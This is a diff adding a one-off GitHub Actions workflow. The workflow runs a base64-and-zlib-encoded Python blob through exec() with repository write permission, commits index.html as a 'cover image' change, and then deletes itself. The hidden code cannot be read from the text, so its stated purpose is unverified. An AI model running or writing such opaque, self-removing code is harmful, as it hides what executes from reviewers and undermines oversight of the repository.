@@ -1,0 +1,24 @@
+name: caronline-card
+on:
+  push:
+    paths:
+      - '.github/workflows/caronline-card.yml'
+permissions:
+  contents: write
+jobs:
+  patch:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Apply patch and push
+        run: |
+          python3 -c "import base64,zlib;exec(zlib.decompress(base64.b64decode('eNrNVk2T4jYQvfMrejnEUIWwGZjZCRmmarPXpFK1yTEX2RaWBllSSWKM99enJWwCsxvGVHKID9Btq6XXX68laqOtB9e6kYENJEKV7DDnvpbJiOMLbZiamBkwVehSqGqT7P2WPCbTuWW0nExHWpbBDv7heSrFKxSSOrcZc7JaQV6RytJSMOWJ1yS3sLW6Jm7XkocsS5cZvApKcrln5CPqdxngKiepZ+THLANDHmAr2QGEZ7UjOfMNYwpe9s6LbXvSLUML8cpAvzK7lbohXJQlfsi1LZkleS80HDdK78fPfyq48py78ZUssvfWRxtnqOqNzIEswbRkAVbvMcYl2e6lDNEInt93nrKDj/oy65SDg63GSNVa6Q5yj7y3Ww4CE55fdS6k8C38QGvzE/yiC4yRVgM8SYMrQ1zmy97hI3wJrl5H8Q7l6EoeKia+irGH2pPl+Pn3mmIZfqYWvmBlUAmfjHlK+fK9vKSYmBty15DFCnj46dMQcF1m4dswr46FeZGesyIsEDEa9DXYqY5boXYkg8H1InqUW0qclqIEFAqKGETJoI/i+PkpFf9FWL57HIYFc0JzfBEEzJb32J4rIFZU3KMQcTxi1P7OYeif66COgJKRYs1VtvhACHwOPQuiphWeT65tepbYU8Nz8rAa2vUx8T21vEsBoq7A2QJ5zHvj1mm641Syksmc7iRt2nklPN/nc6FTTJpWUihGigBl/mKqMVDpN+Nv6pwaA3HRGnKrG8dmCFLvgKoSDG1n0OCu4BsNhmvFwBUWCc5heekG+Rg8Z4DHgRTORyMa7cMnt6/xtHYMUtPI3WNJv6LaheyUZKEc81io/MhJzfFP5y+s8EcHTkos7VvI8s0hBxL6K5ZUOO/u8e088N04OGbl/jgNTlr6MY4Db6lCRrJoEwrvNgq4hihMl8HterZnJIPwQxpLzSUtVNSQu6EUfePMOCelxcCZEchshT7TYldabcKoxQ/1UIT/apDcNkwGJPZ/OXR6shNbCHwnFPD1KHwwOBH8JKEy3J1abG9fcFbOQGnPYy9rKHUyjWvxRjZnB+En2TRsxOcF1oCfoB9T+LCBxcWOn37+7csfa2AHg13KShRo4WULgTCC57nUxW6GocAySmYXm705bTGN1z6O1zsjacHCmllwA2963VUwaZLv3Qcbi4Gd8Omow9R5B3oX7UEyVXmOpijgsunoL/546GM=')).decode())"
+          git diff --stat
+          git config user.name 'Khaled Elbaklawy'
+          git config user.email 'khaledelbaklawy@gmail.com'
+          git add index.html
+          git commit -m 'Give the Smart Car Rental card a real cover image'
+          git push
+          git rm --quiet .github/workflows/caronline-card.yml
+          git commit -m 'Remove one-off deploy workflow'
+          git push
